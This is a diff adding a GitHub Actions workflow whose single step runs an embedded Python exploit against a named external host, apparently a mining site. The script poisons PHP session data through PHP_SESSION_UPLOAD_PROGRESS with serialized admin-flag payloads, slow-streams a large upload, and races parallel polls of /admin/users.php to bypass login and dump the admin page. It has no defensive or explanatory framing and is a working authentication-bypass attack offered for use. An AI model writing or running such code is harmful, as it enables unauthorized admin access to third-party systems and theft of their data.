@@ -1,0 +1,72 @@
+name: minerace
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Race upload-progress session poisoning against admin users page
+        run: |
+          python3 - <<'PY'
+          import requests, urllib3, socket, ssl, threading, time, uuid, concurrent.futures
+          urllib3.disable_warnings()
+          HOST = 'mining.aipopo.click'; BASE = 'https://' + HOST
+          H = {'User-Agent': 'Mozilla/5.0'}
+          payloads = [
+            ('login', 'x|b:1;admin_logged_in|b:1;dummy'),
+            ('basic', 'x|b:1;admin_logged_in|b:1;admin_id|i:1;dummy'),
+            ('broad', 'x|b:1;admin_logged_in|b:1;is_admin_logged_in|b:1;admin_id|i:1;admin_user|s:5:"admin";admin_username|s:5:"admin";username|s:5:"admin";is_admin|b:1;logged_in|b:1;is_logged_in|b:1;user_id|i:1;admin_name|s:5:"admin";role|s:5:"admin";admin_role|s:5:"admin";auth|b:1;admin|b:1;dummy'),
+            ('arrays', 'x|b:1;admin_logged_in|b:1;is_admin_logged_in|b:1;admin_id|i:1;admin|a:4:{s:2:"id";i:1;s:8:"username";s:5:"admin";s:8:"loggedin";b:1;s:4:"role";s:5:"admin";};admin_info|a:4:{s:2:"id";i:1;s:8:"username";s:5:"admin";s:8:"loggedin";b:1;s:4:"role";s:5:"admin";};user|a:4:{s:2:"id";i:1;s:8:"username";s:5:"admin";s:8:"loggedin";b:1;s:4:"role";s:5:"admin";};dummy'),
+            ('strings', 'x|b:1;admin_logged_in|s:1:"1";is_admin_logged_in|s:1:"1";admin_id|s:1:"1";dummy'),
+          ]
+          for tag, payload in payloads:
+            s = requests.Session(); s.headers.update(H); s.verify = False
+            g = s.get(BASE + '/admin/login.php', timeout=20)
+            cookies = s.cookies.get_dict()
+            ck = '; '.join(f'{k}={v}' for k, v in cookies.items())
+            print('PREP', tag, g.status_code, {k:len(v) for k,v in cookies.items()}, flush=True)
+            boundary = '----mining' + uuid.uuid4().hex
+            pre = (f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{payload}\r\n'
+                   f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="s.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
+            tail = f'\r\n--{boundary}--\r\n'.encode(); total = 1000 * 1024; flen = total - len(pre) - len(tail)
+            hdr = (f'POST /admin/users.php HTTP/1.1\r\nHost: {HOST}\r\nUser-Agent: Mozilla/5.0\r\nCookie: {ck}\r\n'
+                   f'Content-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+            result = {'found': False}
+            def upload():
+              try:
+                ctx = ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+                so = ctx.wrap_socket(socket.create_connection((HOST,443),timeout=20),server_hostname=HOST)
+                so.sendall(hdr + pre); sent=0; chunk=b'R'*32768
+                while sent < flen:
+                  n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(0.35)
+                so.sendall(tail)
+                try: so.recv(2048)
+                except Exception: pass
+                so.close()
+              except Exception as e: print('UP_ERR',tag,repr(e),flush=True)
+            def poll(idx):
+              while not result['found']:
+                try:
+                  r=requests.get(BASE+'/admin/users.php',headers={**H,'Cookie':ck},timeout=3,verify=False,allow_redirects=False)
+                  if r.status_code != 302 or r.headers.get('location') != 'login.php':
+                    result['found']=True
+                    print('FOUND',tag,idx,r.status_code,r.headers.get('location'),len(r.content),repr(r.text[:6000]),flush=True)
+                    return
+                except Exception: pass
+            up=threading.Thread(target=upload); up.start(); time.sleep(1.0)
+            with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+              fs=[ex.submit(poll,i) for i in range(8)]
+              up.join(timeout=15)
+              time.sleep(0.3); result['found']=True
+              for f in fs: f.result(timeout=3)
+            if result.get('found'):
+              pass
+            try:
+              after=requests.get(BASE+'/admin/users.php',headers={**H,'Cookie':ck},timeout=5,verify=False,allow_redirects=False)
+              print('AFTER',tag,after.status_code,after.headers.get('location'),len(after.content),repr(after.text[:1000]),flush=True)
+              if after.status_code==200: raise SystemExit(0)
+            except SystemExit: raise
+            except Exception as e: print('AFTER_ERR',tag,repr(e),flush=True)
+            time.sleep(0.5)
+          PY
